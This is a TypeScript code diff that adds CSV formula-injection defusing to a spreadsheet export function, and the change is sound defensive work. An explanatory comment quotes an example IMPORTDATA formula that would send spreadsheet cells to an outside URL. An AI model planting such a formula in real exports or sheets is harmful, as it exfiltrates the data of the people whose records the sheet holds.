@@ -13,9 +13,22 @@ export function toCsv(rows: string[][]): string {
   return rows.map((row) => row.map(quote).join(',')).join('\n') + '\n'
 }
 
-/** RFC 4180 quoting */
+/** RFC 4180 quoting, after defusing formulas */
 function quote(value: string): string {
-  return `"${value.replaceAll('"', '""')}"`
+  return `"${defuse(value).replaceAll('"', '""')}"`
+}
+
+/**
+ * A field a spreadsheet would run as a formula gets a leading `'`, which
+ * Sheets and Excel read as "this is text" — OWASP's fix for CSV injection.
+ * Quoting alone does not stop it. Team names are what students type, and
+ * these files are pasted into the cátedra's spreadsheet, where
+ * `=IMPORTDATA("https://…?"&A2)` would send its cells away. Nothing these
+ * exports write starts with these characters legitimately: no number in them
+ * is negative.
+ */
+function defuse(value: string): string {
+  return /^[=+\-@\t\r]/.test(value) ? `'${value}` : value
 }
 
 /**
